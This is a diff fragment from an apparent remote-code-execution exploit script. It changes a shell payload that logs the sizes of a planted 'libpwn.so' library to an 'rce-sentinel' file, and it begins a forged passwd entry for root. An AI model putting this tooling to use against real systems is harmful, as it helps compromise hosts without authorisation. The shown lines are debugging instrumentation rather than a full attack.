@@ -947,7 +947,8 @@ printf 'P6K ' >> /scratch/rce-sentinel
 # run 103: the p6s-S console line drowned in the 12-line keep window - the
 # byte sizes ride the SENTINEL instead (B=image payload, C=share copy; the
 # loader verdict itself rides the p6n console lines, run 102)
-printf 'B:%s C:%s CP:%s/%s ' "$(stat -c %s /bin/libpwn.so 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn.so 2>/dev/null)" "$(cat /scratch/cp.rc 2>/dev/null)" "$(head -c 25 /scratch/cp.err 2>/dev/null)" >> /scratch/rce-sentinel
+cp /bin/libpwn.so /scratch/share/libpwn.sek
+printf 'B:%s C:%s D:%s DF:%s ' "$(stat -c %s /bin/libpwn.so 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn.so 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn.sek 2>/dev/null)" "$(tail -c 20 /scratch/cp.df 2>/dev/null | tr -d '\n')" >> /scratch/rce-sentinel
 sleep 60
 """
 P6_PASSWD = (b"root:x:0:0:root:/root:/bin/false\n"
